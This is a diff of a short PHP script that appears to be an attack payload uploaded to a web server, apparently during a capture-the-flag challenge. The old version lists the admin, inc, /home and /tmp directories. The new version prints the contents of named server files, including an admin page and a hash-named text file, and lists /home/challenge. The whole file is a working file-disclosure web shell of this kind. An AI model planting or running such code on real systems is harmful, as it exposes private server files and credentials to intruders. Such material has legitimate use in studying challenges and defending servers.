@@ -1,15 +1,27 @@
 <?php
 echo "<pre>";
-echo "ADMIN :\n";
-print_r(scandir("/var/www/html/admin"));
 
-echo "\nINC :\n";
-print_r(scandir("/var/www/html/inc"));
+$files = [
+    "/var/www/html/admin/3e773bace362f590c6c4dd38037b262c.txt",
+    "/var/www/html/admin/index.php",
+    "/var/www/html/index.php",
+    "/var/www/html/inc/navbar.php"
+];
 
-echo "\nHOME :\n";
-print_r(scandir("/home"));
+foreach ($files as $file) {
+    echo "\n========== $file ==========\n";
 
-echo "\nTMP :\n";
-print_r(scandir("/tmp"));
+    if (is_readable($file)) {
+        echo htmlspecialchars(file_get_contents($file));
+    } else {
+        echo "Fichier inaccessible";
+    }
+
+    echo "\n";
+}
+
+echo "\n========== /home/challenge ==========\n";
+print_r(scandir("/home/challenge"));
+
 echo "</pre>";
 ?>
